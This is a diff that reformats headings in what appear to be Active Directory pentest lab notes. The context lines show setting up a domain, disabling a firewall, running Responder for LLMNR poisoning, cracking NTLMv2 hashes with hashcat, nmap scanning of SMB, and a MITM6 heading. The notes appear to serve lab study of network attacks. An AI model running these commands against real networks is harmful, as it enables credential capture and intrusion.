@@ -1,5 +1,5 @@
 
-##**Deploying domain,creating user&group,join vm**
+## **Deploying domain,creating user&group,join vm** ##
 
 Set ip
 
@@ -10,16 +10,16 @@ Off firewall
 Join domain
 
 
-##**LLMNRpoisoning**
+## **LLMNRpoisoning** ##
 
 sudo apt update
 
-#**kali**
+# **kali**
 
 sudo apt install responder hashcat -y
 
 
-#open terminal in kali
+# open terminal in kali
 
 responder -I eth0 -dwv
 
@@ -71,7 +71,7 @@ hashcat -m 5600 hash.txt password.txt
 
 
 
---##**SMB**
+## **SMB** ##
 
 
 
@@ -130,7 +130,7 @@ nmap -p 445 192.168.10.2
 
 
 
----##**MITM6**##--
+## **MITM6** ##
 
 
 Sudo apt update
